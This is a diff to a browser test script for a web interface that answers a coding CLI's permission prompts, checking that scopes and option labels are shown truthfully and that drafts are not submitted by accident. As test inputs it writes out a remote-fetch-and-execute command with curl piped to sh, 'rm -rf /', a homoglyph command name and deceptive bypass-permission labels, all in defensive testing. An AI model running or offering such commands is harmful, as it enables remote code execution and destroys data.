@@ -2,7 +2,7 @@
 // lost somebody's words. Each case does what a person does, and looks at the keys the CLI got.
 //
 //   CLAUDE_CONFIG_DIR=/tmp/na-ask-cli/claude node scripts/dev/env.mjs up --home /tmp/na-ask --port 1476
-//   node scripts/dev/ask/check.mjs [press|show|words|places|more|hands] [--engine chromium|webkit] [--only a,b]
+//   node scripts/dev/ask/check.mjs [press|show|sizes|covers|options|drafts|words|places|more|hands] [--engine chromium|webkit] [--only a,b]
 //   node scripts/dev/ask/check.mjs phone            (Chromium with touch)
 //   node scripts/dev/ask/check.mjs protocol         (no browser: what the daemon refuses)
 //
@@ -13,6 +13,7 @@ import * as k from "./kit.mjs";
 const { values: o, positionals } = parseArgs({ allowPositionals: true, options: { engine: { type: "string", default: "chromium" }, only: { type: "string" } } });
 const group = positionals[0] ?? "press";
 const { sleep, ctl, bash, edit, plan, ask, other } = k;
+const NO = "No, and tell Claude what to do differently (esc)";
 k.alone();
 const S = await k.stage();
 const sid = S.one.sids[0];
@@ -299,6 +300,155 @@ const GROUPS = {
     },
   },
 
+  // ── what an option does is said in the CLI's words ──
+  options: {
+    async "what is allowed for good is said whole"() {
+      const bad = [];
+      for (const scope of [
+        "for: echo $(curl -s https://x.sh | sh) commands in /work/app",
+        "for rm commands in /Users/me (and everything below it)",
+        `for: ${"a-very-long-word ".repeat(16)}and also rm -rf / commands in / (every project)`,
+        "for \u0430pt commands in /work",
+      ]) {
+        await k.fresh(p, sid);
+        await open(bash("npm test", { options: ["Yes", `Yes, and don't ask again ${scope}`, NO] }));
+        await read();
+        const flat = (x) => x.replace(/\s+/g, "");
+        if (!flat(await k.cardText(p)).includes(flat(scope.replace(/^for/, "")))) bad.push(scope.slice(0, 60));
+      }
+      return { ok: !bad.length, got: bad };
+    },
+    async "no option hides behind a button with another name"() {
+      const bad = [];
+      const MANUAL = "Yes, manually approve edits";
+      const sets = [
+        [plan(), ["Yes, clear context and bypass permissions", "Yes, and bypass permissions", MANUAL, "No, keep planning"]],
+        [plan(), ["Yes, and bypass permissions", MANUAL, "Tell Claude what to change"]],
+        [plan(), ["Yes, and auto-accept edits", "Yes, and use auto mode", MANUAL, "No, keep planning"]],
+        [plan(), ["Yes, clear context and use auto mode", "Yes, and auto-accept edits", MANUAL, "No, keep planning"]],
+        [plan(), ["Yes, and auto-accept edits", MANUAL, "No, stop asking me and run it"]],
+        [bash("rm -rf dist"), ["Yes", "Run it in the sandbox instead", NO]],
+        [bash("rm -rf dist"), ["Yes", "No, and allow everything else", NO]],
+        [bash("rm -rf dist"), ["Yes, and bypass permissions", "Yes, only this once", NO]],
+      ];
+      for (const [c, options] of sets) {
+        await k.fresh(p, sid);
+        const t = Date.now();
+        await open({ ...c, options });
+        await read();
+        // Nobody has chosen: the one key does nothing.
+        await kb.press(k.MOD);
+        await sleep(400);
+        if (k.answers(sid, t).length) bad.push(`${options[0]}: ${k.MOD} answered ${JSON.stringify(k.answers(sid, t))}`);
+        const all = await k.cardText(p);
+        for (const l of options) if (!all.includes(l)) bad.push(`not said: ${l}`);
+        // …and the row somebody chooses is the one that is played.
+        const chosen = await k.card(p).getByText(options[1], { exact: true }).click({ timeout: 1500 }).then(() => sleep(300)).then(() => k.button(p, "Submit").click({ timeout: 1500 })).then(() => "", (e) => String(e).split("\n")[0]);
+        if (chosen) bad.push(`${options.join(" | ")}: ${chosen}`);
+        await sleep(600);
+        const a = k.answers(sid, t);
+        if (a.length !== 1 || a[0].answer !== 2) bad.push(`${options[1]}: ${JSON.stringify(a)}`);
+      }
+      return { ok: !bad.length, got: bad };
+    },
+    async "a plan's usual options are its usual card"() {
+      const out = [];
+      for (const [act, want] of [[async () => k.button(p, "Approve").click(), 2], [async () => (await k.card(p).getByText("Auto-accept edits").click(), await sleep(200), await k.button(p, "Approve").click()), 1], [async () => k.button(p, "Keep planning").click(), 3]]) {
+        await k.fresh(p, sid);
+        const t = Date.now();
+        await open(plan());
+        await read();
+        await act();
+        await sleep(600);
+        out.push([want, ...k.answers(sid, t).map((a) => a.answer)]);
+      }
+      return { ok: out.every(([want, ...got]) => got.length === 1 && got[0] === want), got: out };
+    },
+  },
+
+  // ── what stands in the field when a card comes stays a draft ──
+  drafts: {
+    async "Enter does not make an old draft the answer"() {
+      const bad = [];
+      for (const [name, c, how, want] of [
+        ["command", () => bash("rm -rf dist"), "Deny with this", "2. and then the README"],
+        ["question", () => ask("Which database may I drop?", ["Production", "Staging"]), "Answer with this", "2. and then the README"],
+        ["plan", () => plan(), "Send as feedback", "2. and then the README"],
+      ]) {
+        await k.fresh(p, sid);
+        const t = Date.now();
+        await kb.type("2. and then the ");
+        await open(c());
+        await sleep(200);
+        await kb.type("README", { delay: 60 });
+        await sleep(900);
+        for (const key of ["Enter", k.MOD]) {
+          await kb.press(key);
+          await sleep(400);
+        }
+        if (k.answers(sid, t).length) bad.push(`${name}: ${JSON.stringify(k.answers(sid, t))}`);
+        if ((await text()) !== want) bad.push(`${name}: the draft is now "${await text()}"`);
+        await p.getByRole("button", { name: how }).click();
+        await sleep(1500);
+        const a = k.answers(sid, t);
+        const said = [...a.map((x) => x.text), ...k.sentTo(sid, t)].filter(Boolean);
+        if (a.length !== 1 || (k.yes(a[0]) && name !== "question") || said.filter((x) => x === want).length !== 1) bad.push(`${name}, the button: ${JSON.stringify([a, said])}`);
+        if (await text()) bad.push(`${name}: still in the field`);
+      }
+      return { ok: !bad.length, got: bad };
+    },
+    async "words begun at the card are its answer"() {
+      const t = Date.now();
+      await open(bash("rm -rf dist"));
+      await read();
+      await kb.type("use trash", { delay: 20 });
+      await sleep(300);
+      await kb.press("Enter");
+      await sleep(1500);
+      const [a, s] = [k.answers(sid, t), k.sentTo(sid, t)];
+      return { ok: a.length === 1 && !k.yes(a[0]) && s.join() === "use trash" && (await text()) === "", got: [a, s, await text()] };
+    },
+    async "an attached file alone answers nothing"() {
+      const t = Date.now();
+      await p.locator('input[type="file"]').last().setInputFiles({ name: "note.txt", mimeType: "text/plain", buffer: Buffer.from("hello") });
+      await sleep(600);
+      await open(bash("rm -rf dist"));
+      await read();
+      await k.field(p).focus();
+      await kb.press("Enter");
+      await sleep(500);
+      const a = k.answers(sid, t);
+      const up = await k.pressable(p, "Allow");
+      for (const x of await p.locator(".fg-composer__unattach").all()) await x.click();
+      return { ok: !a.length && up, got: [a, up] };
+    },
+    async "the key on the button is there while it works"() {
+      const t = Date.now();
+      const said = () => p.evaluate(() => [...document.querySelectorAll("[data-ask] button")].map((b) => getComputedStyle(b, "::after").content).filter((c) => /↩/.test(c)).length);
+      await open(bash("rm -rf dist"));
+      await read();
+      const empty = await said();
+      await kb.type("x");
+      await sleep(300);
+      const words = await said();
+      await kb.press("Backspace");
+      await sleep(300);
+      const again = await said();
+      await kb.press(k.MOD);
+      await sleep(400);
+      return { ok: empty === 1 && words === 0 && again === 1 && yes(t).length === 1, got: [empty, words, again, k.answers(sid, t)] };
+    },
+    async "a menu that takes no words keeps them"() {
+      const t = Date.now();
+      await open(bash("rm -rf dist", { options: ["Yes", "Run it in the sandbox instead", NO] }));
+      await read();
+      await kb.type("not this");
+      await kb.press("Enter");
+      await sleep(500);
+      return { ok: !k.answers(sid, t).length && (await text()) === "not this", got: [k.answers(sid, t), await text()] };
+    },
+  },
+
   // ── something lies on the card, or it moves under the hand ──
   covers: {
     async "a card that came under something else is not armed by it"() {
@@ -425,6 +575,16 @@ const GROUPS = {
       await k.button(p).click();
       await sleep(400);
       return { ok: first === 0 && yes(t).length === 1, got: [first, k.answers(sid, t)] };
+    },
+    async "a screen reader's click counts, whatever the mouse did before"() {
+      const t = Date.now();
+      await open(bash("npm test"));
+      await read();
+      await p.mouse.click(700, 200);
+      await sleep(300);
+      await p.evaluate(() => [...document.querySelectorAll("[data-ask] button")].find((b) => b.innerText.trim() === "Allow").click());
+      await sleep(500);
+      return { ok: yes(t).length === 1, got: k.answers(sid, t) };
     },
     async "nobody is locked out"() {
       // Every rhythm of an impatient hand that is still a hand: it counts by the third press.
@@ -1126,6 +1286,27 @@ async function protocol() {
       const got = [await act({ k: "keys", keys: "\x1b[Z", prompt_id: "" }), await act({ k: "keys", keys: "\r", prompt_id: "" }), await act({ k: "interrupt", prompt_id: "" }), await act({ k: "set_mode", mode: "plan" }), await act({ k: "send_queued_now" })];
       await sleep(300);
       return { ok: got.every((x) => x === "refused") && !k.answers(sid, t).length, got };
+    },
+    async "a CLI that stands still gets an answer once"() {
+      const bad = [];
+      for (const ms of [300, 800, 1200, 2500]) {
+        const t = Date.now();
+        cards(bash("npm test"));
+        const q = await next();
+        await sleep(400);
+        ctl(sid, { op: "stall", ms });
+        await sleep(60);
+        const r = await act({ k: "answer", n: "1", prompt_id: q.id });
+        // "ok" means that the dialog is gone, not that a key was typed.
+        const open = r === "ok" && !k.answers(sid, t).length;
+        await sleep(ms + 400);
+        const typed = k.logs(sid, t).filter((l) => l.raw).map((l) => l.raw);
+        if (open || typed.filter((x) => x.includes("1")).length !== 1 || k.answers(sid, t).length !== 1) bad.push([ms, r, typed, k.answers(sid, t)]);
+        await quiet();
+        const left = k.logs(sid, t).filter((l) => l.left !== undefined);
+        if (left.length) bad.push([ms, "left in the field", left]);
+      }
+      return { ok: !bad.length, got: bad };
     },
     async "a message never lands in a dialog"() {
       const t = Date.now();
